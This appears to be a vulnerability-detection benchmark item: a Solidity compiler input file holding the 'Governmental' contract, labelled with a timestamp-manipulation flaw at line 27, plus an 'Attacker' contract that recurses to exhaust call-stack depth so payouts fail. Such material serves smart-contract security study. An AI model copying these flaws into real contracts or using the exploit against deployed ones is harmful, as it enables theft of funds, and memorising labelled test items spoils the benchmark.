@@ -1,0 +1,19 @@
+{
+  "language": "Solidity",
+  "settings": {
+    "outputSelection": {
+      "*": {
+        "*": [
+          "abi",
+          "evm.bytecode",
+          "evm.deployedBytecode"
+        ]
+      }
+    }
+  },
+  "sources": {
+    "governmental_survey.sol": {
+      "content": "/*\n * @source: http://blockchain.unica.it/projects/ethereum-survey/attacks.html#governmental\n * @author: -\n * @vulnerable_at_lines: 27\n */\n\n//added pragma version\npragma solidity ^0.4.0;\n\ncontract Governmental {\n  address public owner;\n  address public lastInvestor;\n  uint public jackpot = 1 ether;\n  uint public lastInvestmentTimestamp;\n  uint public ONE_MINUTE = 1 minutes;\n\n  function Governmental() {\n    owner = msg.sender;\n    if (msg.value\u003c1 ether) throw;\n  }\n\n  function invest() {\n    if (msg.value\u003cjackpot/2) throw;\n    lastInvestor = msg.sender;\n    jackpot += msg.value/2;\n    // \u003cyes\u003e \u003creport\u003e TIME_MANIPULATION\n    lastInvestmentTimestamp = block.timestamp;\n  }\n\n  function resetInvestment() {\n    if (block.timestamp \u003c lastInvestmentTimestamp+ONE_MINUTE)\n      throw;\n\n    lastInvestor.send(jackpot);\n    owner.send(this.balance-1 ether);\n\n    lastInvestor = 0;\n    jackpot = 1 ether;\n    lastInvestmentTimestamp = 0;\n  }\n}\n\ncontract Attacker {\n\n  function attack(address target, uint count) {\n    if (0\u003c=count \u0026\u0026 count\u003c1023) {\n      this.attack.gas(msg.gas-2000)(target, count+1);\n    }\n    else {\n      Governmental(target).resetInvestment();\n    }\n  }\n}\n"
+    }
+  }
+}
